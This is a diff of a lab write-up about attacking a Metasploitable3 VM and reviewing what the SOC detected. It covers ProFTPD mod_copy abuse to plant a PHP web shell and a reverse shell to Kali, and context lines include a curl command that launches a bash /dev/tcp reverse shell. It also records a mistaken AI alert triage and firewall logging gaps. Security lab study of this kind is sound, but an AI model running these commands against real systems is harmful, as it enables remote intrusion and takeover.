@@ -36,6 +36,22 @@ nc -nlvp 4444
 curl -s -G 'http://192.168.4.22/c.php' --data-urlencode "c=bash -c 'bash -i >& /dev/tcp/192.168.2.84/4444 0>&1'"
 ```
 
+The scan found ProFTPD 1.3.5, OpenSSH 6.6, Apache with Drupal and phpMyAdmin, Samba 4.3.11, CUPS, MySQL and Jetty:
+
+![Nmap service scan of Metasploitable3](images/004-1-nmap.png)
+
+mod_copy copies files on the server before any login. The first try copied `/etc/hostname` into the web root, to prove it. The second wrote a one-line PHP web shell:
+
+![SITE CPFR / SITE CPTO without logging in](images/004-2-modcopy.png)
+
+The web shell runs commands as `www-data` (the output comes after ProFTPD's log line, because the shell was made from a copied log entry):
+
+![c.php?c=id returns uid=33(www-data)](images/004-3-webshell-id.png)
+
+After the allow rule was changed, the reverse shell connected back to Kali:
+
+![Reverse shell from Metasploitable3 as www-data](images/004-4-reverse-shell.png)
+
 ## What the SOC saw
 
 | Time (PST) | Source | Rule / event | What it shows |
@@ -50,7 +66,19 @@ curl -s -G 'http://192.168.4.22/c.php' --data-urlencode "c=bash -c 'bash -i >& /
 
 AI triage on #2668 (before exercise C was declared): true positive, Medium, to Tier 2. It took the alert's direction at face value and told me to investigate Metasploitable, and it mapped T1071.001 instead of T1046.
 
-Screenshots: TODO (Nmap results, the Telegram notices, the `SITE CPFR/CPTO` replies, `uid=33(www-data)`, the `www-data` shell prompt, the "Isolated Networks" policy with its hit count, the Wazuh audit event, IRIS #2668).
+The triage comment on #2668. The IoCs list the gateway as the source, and the recommendation points at Metasploitable, the victim:
+
+![Triage of #2668, part 1](images/004-6-iris-triage-1.png)
+![Triage of #2668, part 2: IoCs, pivot queries and the policy correction](images/004-7-iris-triage-2.png)
+
+What dropped the first reverse shell: all four networks share the **Internal** zone, and the built-in "Isolated Networks" policy blocks traffic between them (thousands of hits, none of them logged to the SIEM):
+
+![UniFi zones and the Isolated Networks policy](images/004-5-isolated-networks.png)
+
+Firewall changes did reach Wazuh, as "Config Modified" events at level 3. The 14:19 one is the allow-rule change; the one opened here is a later content-filter change:
+
+![UniFi Config Modified events in Wazuh](images/004-8-wazuh-audit-list.png)
+![Rule 100200, level 3](images/004-9-wazuh-audit-rule.png)
 
 ## Gaps
 
